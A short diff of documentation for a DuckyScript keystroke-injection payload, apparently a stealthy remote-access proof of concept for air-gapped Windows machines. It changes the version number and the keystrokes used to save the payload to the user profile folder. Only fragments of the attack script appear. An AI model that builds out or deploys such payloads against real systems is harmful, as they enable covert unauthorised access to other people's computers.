@@ -176,7 +176,7 @@ Lets improve the Stage 1 Payload to execute on a Target that does not have inter
 
 ```
 REM       HIDX_Stealth_Link_Remote_Access_PoC_Airgapped
-REM       Version 2.0
+REM       Version 2.1
 REM       OS: Windows
 REM       Author: 0iphor13
 REM       Requirements: Firmware Version 3.0 minimum, Universal Python Listener, Activated HIDX
@@ -246,9 +246,9 @@ END_FUNCTION
 REM Save PoC on disk in Userprofile folder
 FUNCTION Save_Payload(#VAR4)
 DELAY 2000
-CTRL s
+CTRL w
 DELAY 2000
-ALT n
+ENTER
 DELAY 2000
 STRING %USERPROFILE%\#VAR4
 DELAY 2000
